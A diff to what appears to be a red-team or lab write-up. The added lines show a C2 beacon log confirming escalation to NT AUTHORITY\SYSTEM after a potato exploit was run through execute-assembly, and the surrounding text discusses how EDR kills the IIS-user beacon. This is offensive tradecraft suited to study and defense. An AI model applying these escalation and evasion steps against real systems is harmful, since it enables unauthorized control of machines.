@@ -443,6 +443,17 @@ So ill use `execute-assembly` to execute it in memory and ill just re run the up
 
 And just as i thought this kills my IIS user beacon, this is because execute assembly, unlike cobalt strike, spawns the proccess (in this case deadpotato.exe) under the parent (in this case updater.exe) so it flags the deadpotato which also kills the updater process
 
+```python
+[27/12 19:58:35] ethan [af7d71fa] beacon > getuid
+[27/12 19:58:35] [*] Task: get username of current token
+[27/12 19:58:40] [*] Agent called server, sent [12 bytes]
+[27/12 19:58:40] [+] You are 'NT AUTHORITY\SYSTEM' (elevated)
+
++--- Task [af7d71fa] closed ----------------------------------------------------------+
+```
+
+But my SYSTEM beacon remains alive
+
 
 
 
